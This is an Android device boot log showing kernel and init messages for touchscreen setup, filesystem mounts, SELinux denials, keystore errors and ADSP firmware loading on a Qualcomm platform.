+[-] PS| <3>[    8.471400][   T98] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <3>[    8.484783][   T98] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <6>[    8.490268][  T235] coresight-tmc 8048000.tmc: Adding to iommu group 21
+[-] PS| <6>[    8.500194][  T235] coresight-tmc 8048000.tmc: setting tmc etr sw usb buf size 0x4000000
+[-] PS| <14>[    8.538097][  T142] init: wait for '/dev/block/platform/soc/4744000.sdhci' took 0ms
+[-] PS| <3>[    8.640413][  T263] wlan: Loading driver v2.0.9.22D +PANIC_ON_BUG; cld:Ibbb7bf29cc,Ie2d16a2935,If017c96466,Iffe4f79b7c,Ie95f44bf18,I7038fb2c7e,I178a6c249a,Ibe12e8bf74,I92dc3ac3f2,Ibba1da1bb7,Ic0ee6a0315,Ib861fcaaf9,I5069687ecd,Ib29c63ddbe,I4bf36b8e31,Ief1b72cc3e,Id15ccfed5b,I3649ee8284,Ia7419a9e61,I856075d00f,I2e7f1b4c38,I36cfbc6c1e,Ied0a565966,I7e7c0c70e1,I8ddf70949f,I9dc91acf8d,Ib2e8795b23,Iba82f24807,I283608828a,I601a73a118,Ic22cc7dcf6,I571f1cf15d,Ib13cab35dc,I5d9ec2f82a,I7be9f39c1e,Ic3cffeebd0,Iadba338b1b,I9b28020af1,I7e4ccdb962,Ie03745483c,Ica5c46d6fe,Iaf78c34862,I582fb582e1,Ibdc91d3f27,Ia11feffa3b,I85a2d9ded4,Ib1209d3b4b,I2e602eb96a,Ic7427cdb8b,I79669b85dc; cmn:I042c13078e,I5ad1928776,I7758c6e4d8,I39b9cd82ab,I05e5a9a02f,I2b6cee6038,I70401ae14e,I2c7a7641b7,I490a6ced3a,I8be44f277a,Ibb9739d6b5,I64e662d522,I9778a3e0ce,Ia9226e4836,I06f689ba48,I5bdbd44cdf,I3edb0a32a1,Iad7448868c,I6ef89706b9,I0570dbf7c8,I5eaacf3640,I6e3b9fc4bf,I35b362bc89,Ia4302f5b22,I558debff04,Id8e2f4942d,I1c8a
+[-] PS| <6>[    8.665726][  T263] wlan_hdd_state wlan major(480) initialized
+[-] PS| <6>[    8.679723][  T246] bt541_ts_device 1-0020: bt541_power_sequence: chip code = 0xe622
+[-] PS| <6>[    8.747091][  T246] bt541_ts_device 1-0020: bt541_power_sequence: OK
+[-] PS| <6>[    8.747116][  T246] bt541_ts_device 1-0020: init_touch: B
+[-] PS| <6>[    8.753544][  T246] bt541_ts_device 1-0020: ic_int_mask=2079:
+[-] PS| <6>[    8.754087][  T246] bt541_ts_device 1-0020: init_touch: Send reset command
+[-] PS| <3>[    8.759169][  T246] bt541_ts[init_touch        : 1863] N count = 0
+[-] PS| <3>[    8.759617][  T246] bt541_ts[init_touch        : 1868] U count = 2
+[-] PS| <3>[    8.760057][  T246] bt541_ts[init_touch        : 1873] AFE frequency = 81
+[-] PS| <3>[    8.761398][  T246] bt541_ts_device[ts_check_need_upgrade: 1449] cur version = 0x8, new version = 0x8
+[-] PS| <3>[    8.761425][  T246] bt541_ts_device[ts_check_need_upgrade: 1459] cur minor version = 0x3, new minor version = 0x3
+[-] PS| <3>[    8.761435][  T246] bt541_ts_device[ts_check_need_upgrade: 1465] cur reg data version = 0xa, new reg data version = 0xa
+[-] PS| <3>[    8.762848][  T246] bt541_ts[init_touch        : 1933] max supported finger num = 2
+[-] PS| <3>[    8.762879][  T246] bt541_ts[init_touch        : 1935] set other configuration
+[-] PS| <3>[    8.768413][  T246] bt541_ts[init_touch        : 1981] successfully initialized
+[-] PS| <3>[    8.768445][  T246] bt541_ts_device[bt541_ts_probe    : 4285] KEY_WAKEUP/KEY_SLEEP capability register finish
+[-] PS| <3>[    8.768461][  T246] bt541_ts[bt541_ts_probe    : 4319] register zinitix_ts input device 
+[-] PS| <6>[    8.768632][  T246] input: zinitix_ts as /devices/platform/soc/4ac0000.qcom,qupv3_0_geni_se/4a84000.i2c/i2c-1/1-0020/input/input3
+[-] PS| <3>[    8.768651][  T246] bt541_ts_device 1-0020: [touch]zinitix_ts_open()+1
+[-] PS| <6>[    8.783160][    T1] EXT4-fs (mmcblk0p10): mounted filesystem with ordered data mode. Opts: barrier=1. Quota mode: none.
+[-] PS| <6>[    8.783528][  T246] bt541_ts_device 1-0020: bt541_ts_probe: SUCCESS
+[-] PS| <3>[    8.783882][  T550] bt541_ts_device[zinitix_check_dsi_panel_dt: 3944] zinitix_check_dsi_panel_dt: node handle successfully parsed !
+[-] PS| <3>[    8.783919][  T550] bt541_ts_device[zinitix_check_dsi_panel_dt: 3950] zinitix_check_dsi_panel_dt: active panel selected !
+[-] PS| <3>[    8.783928][  T550] bt541_ts_device[ts_active_panel_detect_work: 1102] active_panel success 0
+[-] PS| <3>[    8.783938][  T550] bt541_ts_device[ts_active_panel_detect_work: 1118] bt541 register panel_event_notifier_register success
+[-] PS| <38>[    8.800409][  T521] logd.auditd: start
+[-] PS| <6>[    8.809204][    T1] EXT4-fs (mmcblk0p23): mounted filesystem with ordered data mode. Opts: barrier=1. Quota mode: none.
+[-] PS| <14>[    8.817784][  T521] logd: Loaded bug_map file: /system_ext/etc/selinux/bug_map
+[-] PS| <14>[    8.817975][  T521] logd: Loaded bug_map file: /vendor/etc/selinux/selinux_denial_metadata
+[-] PS| <14>[    8.820688][  T521] logd: Loaded bug_map file: /system/etc/selinux/bug_map
+[-] PS| <6>[    8.839417][    T1] EXT4-fs (mmcblk0p15): mounted filesystem with ordered data mode. Opts: barrier=1. Quota mode: none.
+[-] PS| <3>[    8.897849][  T484] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <15>[    8.920085][  T568] vdc: Waited 0ms for vold
+[-] PS| <6>[    8.920410][  T550] msm-dwc3 4e00000.hsusb: DWC3 exited from low power mode
+[-] PS| <6>[    8.922035][  T550] dwc3 4e00000.dwc3: Adding to iommu group 22
+[-] PS| <4>[    8.922751][  T550] dwc3 4e00000.dwc3: Configuration mismatch. dr_mode forced to gadget
+[-] PS| <6>[    8.948440][  T550] sps_register_bam_device: sps:BAM 0x0000000004f04000 is registered
+[-] PS| <6>[    8.948895][  T550] msm-dwc3 4e00000.hsusb: dwc3 msm iommu fault handler registered
+[-] PS| <3>[    9.236520][  T581] Error: adsprpc (4513): sscrpcd: fastrpc_get_info_from_dsp: could not obtain dsp information, err val -19
+[-] PS| <15>[    9.247679][  T588] vdc: Waited 0ms for vold
+[-] PS| <3>[    9.677088][  T608] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| <3>[    9.825168][    T6] of_batterydata_get_best_profile: No battery data found
+[-] PS| <3>[    9.825202][    T6] QCOM-STEPCHG: get_step_chg_jeita_setting_from_profile: Couldn't find profile
+[-] PS| <14>[   10.558735][  T613] ueventd: firmware: loading 'regulatory.db' for '/devices/platform/regulatory.0/firmware/regulatory.db'
+[-] PS| <6>[   10.721236][    T8] (virq:irq_count)- GICv3:arch_timer(11):9202 GICv3:IPI(2):5340 GICv3:IPI(1):4320 GICv3:mmc0(25):2074 GICv3:glink-native-rpm-glink(24):825 GICv3:IPI(6):369 GICv3:arch_mem_timer(13):126 GICv3:i2c_geni(157):124 GICv3:4520300.qcom,bwmon-ddr(31):63 GICv3:arm-pmu(15):30 
+[-] PS| <6>[   10.721294][    T8] (cpu:irq_count)- 0:7825 1:4770 2:4879 3:5041 
+[-] PS| <6>[   10.721308][    T8] (ipi:irq_count)- 0:4320 1:5340 2:0 3:0 4:11 5:369 6:0 
+[-] PS| <3>[   10.977228][    T6] qcom,qpnp-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qpnp-smblite: pl_input_suspend channel unavailable, -19
+[-] PS| <3>[   10.977259][    T6] qcom,qpnp-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qpnp-smblite: Failed to get channels, -19
+[-] PS| <14>[   11.547342][  T549] fsck.f2fs: Info: Fix the reported corruption.
+[-] PS| <14>[   11.548653][  T549] fsck.f2fs: Info: not exist /proc/version!
+[-] PS| <14>[   11.548676][  T549] fsck.f2fs: Info: Segments per section = 1
+[-] PS| <14>[   11.548695][  T549] fsck.f2fs: Info: Sections per zone = 1
+[-] PS| <14>[   11.548704][  T549] fsck.f2fs: Info: sector size = 4096
+[-] PS| <14>[   11.548712][  T549] fsck.f2fs: Info: total sectors = 5373914 (20991 MB)
+[-] PS| <14>[   11.551702][  T549] fsck.f2fs: Info: MKFS version
+[-] PS| <14>[   11.551729][  T549] fsck.f2fs:   "5.15.144-android13-8-gc8ae98590581-ab151"
+[-] PS| <14>[   11.551738][  T549] fsck.f2fs: Info: FSCK version
+[-] PS| <14>[   11.551747][  T549] fsck.f2fs:   from "5.15.144-android13-8-gc8ae98590581-ab151"
+[-] PS| <6>[   11.559750][  T549] F2FS-fs (dm-12): Using encoding defined by superblock: utf8-12.1.0 with flags 0x0
+[-] PS| <5>[   11.594743][  T549] F2FS-fs (dm-12): Mounted with checkpoint version = 3ce39c5d
+[-] PS| <15>[   11.635285][  T619] vdc: Waited 0ms for vold
+[-] PS| <15>[   11.667951][  T620] vdc: Waited 0ms for vold
+[-] PS| <6>[   11.727115][  T549] fscrypt: AES-256-CTS-CBC using implementation "cts-cbc-aes-ce"
+[-] PS| <11>[   11.727697][  T549] vold: keystore2 Keystore generateKey returned service specific error: -67
+[-] PS| <12>[   11.727837][  T549] vold: Failed to generate rollback-resistant key.  This is expected if keystore doesn't support rollback resistance.  Falling back to non-rollback-resistant key.
+[-] PS| <15>[   11.827274][  T623] vdc: Waited 0ms for vold
+[-] PS| <36>[   11.842928][  T565] type=1400 audit(3068048.147:6): avc: denied { getattr } for comm="tombstoned" path="/data/tombstones/tombstone_22" dev="dm-12" ino=35802 scontext=u:r:tombstoned:s0 tcontext=u:object_r:unlabeled:s0 tclass=file permissive=0
+[-] PS| <36>[   11.843242][  T565] type=1400 audit(3068048.147:7): avc: denied { getattr } for comm="tombstoned" path="/data/tombstones/tombstone_23" dev="dm-12" ino=35804 scontext=u:r:tombstoned:s0 tcontext=u:object_r:unlabeled:s0 tclass=file permissive=0
+[-] PS| <11>[   11.892157][  T549] vold: keystore2 Keystore earlyBootEnded returned service specific error: -68
+[-] PS| <14>[   11.943326][  T560] logd: logd reinit
+[-] PS| <11>[   11.945213][  T560] logd: FrameworkListener: read() failed (Connection reset by peer)
+[-] PS| <14>[   11.963254][  T627] apexd: This device does not support updatable APEX. Exiting
+[-] PS| <14>[   11.963411][  T627] apexd: Marking APEXd as activated
+[-] PS| <15>[   12.319604][  T632] vdc: Waited 0ms for vold
+[-] PS| <14>[   12.609812][    T1] init: Service 'derive_classpath' (pid 635) exited with status 0 waiting took 0.129000 seconds
+[-] PS| <14>[   12.609859][    T1] init: Sending signal 9 to service 'derive_classpath' (pid 635) process group...
+[-] PS| <14>[   12.610111][    T1] libprocessgroup: Successfully killed process cgroup uid 1000 pid 635 in 0ms
+[-] PS| <14>[   12.612110][    T1] init: starting service 'odsign'...
+[-] PS| <14>[   12.663457][  T141] init: Wait for property 'odsign.key.done=1' took 46ms
+[-] PS| <14>[   12.664170][    T1] init: starting service 'exec 11 (/system/bin/fsverity_init --lock)'...
+[-] PS| <14>[   12.667756][    T1] init: SVC_EXEC service 'exec 11 (/system/bin/fsverity_init --lock)' pid 637 (uid 0 gid 0+0 context default) started; waiting...
+[-] PS| <14>[   12.668121][    T1] init: Sending signal 9 to service 'odsign' (pid 636) process group...
+[-] PS| <14>[   12.673830][    T1] libprocessgroup: Successfully killed process cgroup uid 0 pid 636 in 5ms
+[-] PS| <14>[   12.674593][    T1] init: Control message: Processed ctl.stop for 'odsign' from pid: 636 (/system/bin/odsign)
+[-] PS| <14>[   12.725424][  T638] apexd: This device does not support updatable APEX. Exiting
+[-] PS| <14>[   12.725549][  T638] apexd: Marking APEXd as ready
+[-] PS| <6>[   12.836113][  T142] Mass Storage Function, version: 2009/09/11
+[-] PS| <6>[   12.836135][  T142] LUN: removable file: (no medium)
+[-] PS| <6>[   12.841619][  T142] file system registered
+[-] PS| <6>[   12.847220][  T142] f_cdev_alloc: port_name:at_usb0 (0000000000000000) portno:(0)
+[-] PS| <6>[   12.848609][  T142] f_cdev_alloc: port_name:at_usb1 (0000000000000000) portno:(1)
+[-] PS| <6>[   12.850108][  T142] f_cdev_alloc: port_name:at_usb2 (0000000000000000) portno:(2)
+[-] PS| <4>[   12.861410][  T142] using random self ethernet address
+[-] PS| <4>[   12.861430][  T142] using random host ethernet address
+[-] PS| <36>[   13.409629][  T565] type=1400 audit(3068049.711:8): avc: denied { write } for comm="init.qcom.usb.s" name="uvc.1" dev="configfs" ino=24868 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.409906][  T565] type=1400 audit(3068049.711:9): avc: denied { write } for comm="init.qcom.usb.s" name="uvc.1" dev="configfs" ino=24868 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.821841][  T565] type=1400 audit(3068050.127:27): avc: denied { write } for comm="ln" name="ss" dev="configfs" ino=24903 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.847534][  T565] type=1400 audit(3068050.151:28): avc: denied { write } for comm="mkdir" name="uncompressed" dev="configfs" ino=24906 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.873665][  T565] type=1400 audit(3068050.175:29): avc: denied { write } for comm="mkdir" name="mjpeg" dev="configfs" ino=24907 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.900321][  T565] type=1400 audit(3068050.203:30): avc: denied { write } for comm="mkdir" name="streaming" dev="configfs" ino=24904 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.926148][  T565] type=1400 audit(3068050.231:31): avc: denied { write } for comm="mkdir" name="header" dev="configfs" ino=24905 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.951888][  T565] type=1400 audit(3068050.255:32): avc: denied { write } for comm="ln" name="header" dev="configfs" ino=24905 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.977486][  T565] type=1400 audit(3068050.279:33): avc: denied { write } for comm="ln" name="header" dev="configfs" ino=24905 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   14.003136][  T565] type=1400 audit(3068050.307:34): avc: denied { write } for comm="ln" name="header" dev="configfs" ino=24905 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   14.028693][  T565] type=1400 audit(3068050.331:35): avc: denied { write } for comm="ln" name="fs" dev="configfs" ino=24911 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   14.054421][  T565] type=1400 audit(3068050.359:36): avc: denied { write } for comm="ln" name="hs" dev="configfs" ino=24912 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <15>[   16.922055][  T802] LibBpfLoader: Loading optional ELF object /apex/com.android.tethering/etc/bpf/test.o with license Apache 2.0
+[-] PS| <14>[   16.922223][  T802] LibBpfLoader: Section bpfloader_min_ver value is 2 [0x2]
+[-] PS| <14>[   16.922373][  T802] LibBpfLoader: Section bpfloader_max_ver value is 65536 [0x10000]
+[-] PS| <14>[   16.922530][  T802] LibBpfLoader: Section size_of_bpf_map_def value is 116 [0x74]
+[-] PS| <14>[   16.922675][  T802] LibBpfLoader: Section size_of_bpf_prog_def value is 92 [0x5c]
+[-] PS| <14>[   16.922694][  T802] LibBpfLoader: BpfLoader version 0x00013 processing ELF object /apex/com.android.tethering/etc/bpf/test.o with ver [0x00002,0x10000)
+[-] PS| <15>[   16.923850][  T802] LibBpfLoader: Loaded code section 3 (xdp_drop_ipv4_udp_ether)
+[-] PS| <15>[   16.924375][  T802] LibBpfLoader: Adding section 3 to cs list
+[-] PS| <15>[   16.926141][  T802] LibBpfLoader: Couldn't find section btf_min_bpfloader_ver (defaulting to 0 [0x0]).
+[-] PS| <15>[   16.926292][  T802] LibBpfLoader: Couldn't find section btf_min_kernel_ver (defaulting to 0 [0x0]).
+[-] PS| <4>[   17.528698][  T802] printk: bpfloader: 1650 output lines suppressed due to ratelimiting
+[-] PS| <6>[   17.555510][  T142] qcom rproc: ab00000.remoteproc-adsp: recovery enabled
+[-] PS| <6>[   17.556959][  T142] qcom rproc: 6080000.remoteproc-mss: recovery enabled
+[-] PS| <6>[   17.558047][  T142] qcom rproc: soc:qcom,rproc-slate: recovery enabled
+[-] PS| <3>[   17.559242][  T142] QDL: msm_enable_dump_mode: enable = 0
+[-] PS| <3>[   17.559272][  T142] QDL: set_download_mode: mode = 0
+[-] PS| <6>[   17.560937][    T6] remoteproc remoteproc0: powering up ab00000.remoteproc-adsp
+[-] PS| <4>[   17.561099][    T6] remoteproc remoteproc0: Direct firmware load for adsp.mdt failed with error -2
+[-] PS| <4>[   17.561114][    T6] remoteproc remoteproc0: Falling back to sysfs fallback for: adsp.mdt
+[-] PS| <14>[   17.566308][  T819] ueventd: firmware: loading 'adsp.mdt' for '/devices/platform/soc/ab00000.remoteproc-adsp/remoteproc/remoteproc0/adsp.mdt'
+[-] PS| <14>[   17.569683][  T819] ueventd: loading /devices/platform/soc/ab00000.remoteproc-adsp/remoteproc/remoteproc0/adsp.mdt took 3ms
+[-] PS| <6>[   17.571297][    T6] remoteproc remoteproc0: Booting fw image adsp.mdt, size 5332
+[-] PS| <6>[   17.572101][    T6] adsprpc: fastrpc_restart_notifier_cb: subsystem lpass is about to start
+[-] PS| <3>[   17.572249][    T6] slatecom_dev:slatecom-rpmsg is not probed yet, waiting for it to be probed
+[-] PS| <4>[   17.576719][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b01 failed with error -2
+[-] PS| <4>[   17.576741][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b01
+[-] PS| <14>[   17.584398][  T822] ueventd: firmware: loading 'adsp.b01' for '/devices/platform/soc/ab00000.remoteproc-adsp/firmware/adsp.b01'
+[-] PS| <14>[   17.587280][  T822] ueventd: loading /devices/platform/soc/ab00000.remoteproc-adsp/firmware/adsp.b01 took 3ms
+[-] PS| <4>[   17.606325][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b02 failed with error -2
+[-] PS| <4>[   17.606346][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b02
+[-] PS| <14>[   17.611947][  T827] ueventd: firmware: loading 'adsp.b02' for '/devices/platform/soc/ab00000.remoteproc-adsp/firmware/adsp.b02'
+[-] PS| <14>[   17.615252][  T827] ueventd: loading /devices/platform/soc/ab00000.remoteproc-adsp/firmware/adsp.b02 took 3ms
+[-] PS| <4>[   17.615657][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b03 failed with error -2
+[-] PS| <4>[   17.615677][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b03
+[-] PS| <14>[   17.622287][  T828] ueventd: firmware: loading 'adsp.b03' for '/devices/platform/soc/ab00000.remoteproc-adsp/firmware/adsp.b03'
+[-] PS| <11>[   17.628413][  T613] ueventd: firmware: could not find firmware for regulatory.db
+[-] PS| <11>[   17.628468][  T613] ueventd: firmware: attempted /etc/firmware/regulatory.db, open failed: No such file or directory
+[-] PS| <11>[   17.628492][  T613] ueventd: firmware: attempted /odm/firmware/regulatory.db, open failed: No such file or directory
+[-] PS| <6>[   17.628853][  T353] cfg80211: failed to load regulatory.db
+[-] PS| <4>[   17.634761][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b04 failed with error -2
+[-] PS| <4>[   17.634783][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b04
+[-] PS| <4>[   17.681816][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b05 failed with error -2
+[-] PS| <4>[   17.681840][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b05
+[-] PS| <4>[   17.717689][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b06 failed with error -2
+[-] PS| <4>[   17.717713][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b06
+[-] PS| <4>[   17.727403][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b07 failed with error -2
+[-] PS| <4>[   17.727425][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b07
+[-] PS| <4>[   17.734638][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b08 failed with error -2
+[-] PS| <4>[   17.734661][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b08
+[-] PS| <4>[   17.742095][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b09 failed with error -2
+[-] PS| <4>[   17.742661][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b09
+[-] PS| <4>[   17.751510][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b10 failed with error -2
+[-] PS| <4>[   17.751532][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b10
+[-] PS| <4>[   17.759459][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b12 failed with error -2
+[-] PS| <4>[   17.759481][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b12
+[-] PS| <4>[   17.767930][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b13 failed with error -2
+[-] PS| <4>[   17.767951][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b13
+[-] PS| <4>[   17.775531][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b14 failed with error -2
+[-] PS| <4>[   17.775556][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b14
+[-] PS| <4>[   17.785782][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b15 failed with error -2
+[-] PS| <4>[   17.785805][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b15
+[-] PS| <4>[   17.802041][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b16 failed with error -2
+[-] PS| <4>[   17.802070][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b16
+[-] PS| <4>[   17.811234][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b17 failed with error -2
+[-] PS| <4>[   17.811259][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b17
+[-] PS| <4>[   17.821753][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b18 failed with error -2
+[-] PS| <4>[   17.822137][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b18
+[-] PS| <4>[   17.830153][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b19 failed with error -2
+[-] PS| <4>[   17.830178][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b19
+[-] PS| <4>[   17.877482][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b20 failed with error -2
+[-] PS| <4>[   17.877504][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b20
+[-] PS| <4>[   17.894977][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b21 failed with error -2
+[-] PS| <4>[   17.894998][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b21
+[-] PS| <4>[   17.901034][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b22 failed with error -2
+[-] PS| <4>[   17.901058][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b22
+[-] PS| <4>[   17.913131][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b23 failed with error -2
+[-] PS| <4>[   17.913155][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b23
+[-] PS| <4>[   17.921826][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b24 failed with error -2
+[-] PS| <4>[   17.921847][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b24
+[-] PS| <4>[   17.932383][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b25 failed with error -2
+[-] PS| <4>[   17.932409][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b25
+[-] PS| <4>[   17.944492][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b26 failed with error -2
+[-] PS| <4>[   17.944516][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b26
+[-] PS| <4>[   17.951248][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b27 failed with error -2
+[-] PS| <4>[   17.951269][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b27
+[-] PS| <4>[   17.959123][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b28 failed with error -2
+[-] PS| <4>[   17.959144][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b28
+[-] PS| <11>[   17.962382][  T141] init: Unable to set property 'ro.vendor.qc_aon_presence' from uid:0 gid:0 pid:877: Read-only property was already set
+[-] PS| <4>[   17.969469][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b29 failed with error -2
+[-] PS| <4>[   17.969489][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b29
+[-] PS| <4>[   17.990624][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b30 failed with error -2
+[-] PS| <4>[   17.990646][    T6] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b30
+[-] PS| <6>[   18.184444][    T7] Info: adsprpc (101): kworker/0:0H: fastrpc_rpmsg_probe: opened rpmsg channel for lpass
+[-] PS| <6>[   18.188172][    T6] adsprpc: fastrpc_restart_notifier_cb: lpass subsystem is up
+[-] PS| <3>[   18.188400][    T6] slatecom_dev:slatecom-rpmsg is not probed yet, waiting for it to be probed
+[-] PS| <6>[   18.189691][    T6] remoteproc remoteproc0: remote processor ab00000.remoteproc-adsp is now up
+[-] PS| <6>[   18.190256][    T7] qcom_smd_qrtr_probe:SMD QRTR driver probed
+[-] PS| <6>[   18.193545][    T7] qcom,gpr ab00000.remoteproc-adsp:glink-edge.adsp_apps.-1.-1: Adding GPR dev: gprsvc:spf_core:2:3
+[-] PS| <3>[   18.193960][    T7] spf_core_probe
+[-] PS| <6>[   18.194046][    T7] qcom,gpr ab00000.remoteproc-adsp:glink-edge.adsp_apps.-1.-1: Adding GPR dev: gprsvc:audio-pkt:2:17
+[-] PS| <6>[   18.194195][    T7] qcom,gpr ab00000.remoteproc-adsp:glink-edge.adsp_apps.-1.-1: Adding GPR dev: gprsvc:q6prm:2:7
+[-] PS| <6>[   18.195091][  T484] spf_core_add_child_devices:enumarate machine driver
+[-] PS| <6>[   18.195853][    T7] audio_notifier_reg_service: service PDR_ADSP is in use
+[-] PS| <6>[   18.195881][    T7] audio_prm_service_cb: Service opcode 0x0
+[-] PS| <6>[   18.195890][    T7] audio_prm_probe: prm probe success
+[-] PS| <6>[   18.196249][    T7] qcom,gpr ab00000.remoteproc-adsp:glink-edge.adsp_apps.-1.-1: gpr_probe: gpr-lite probe success
+[-] PS| <6>[   18.196603][  T502] qcom,gpr ab00000.remoteproc-adsp:glink-edge.adsp_apps.-1.-1: gpr_notifier_register: registered via subsys_notif_register for domain id(2)
+[-] PS| <6>[   18.210928][   T68] coresight-remote-etm soc:audio_etm0: Connection established between QMI handle and 5 service
+[-] PS| <6>[   18.297175][  T484] spf-core-platform soc:spf_core_platform: __spf_core_is_apm_ready: send_command ret
+[-] PS| <6>[   18.297372][    C0] qcom-spf_core gprsvc:spf_core:2:3: spf_core_callback: Payload 2001007
+[-] PS| <6>[   18.297386][    C0] qcom-spf_core gprsvc:spf_core:2:3: spf_core_callback: sucess response received
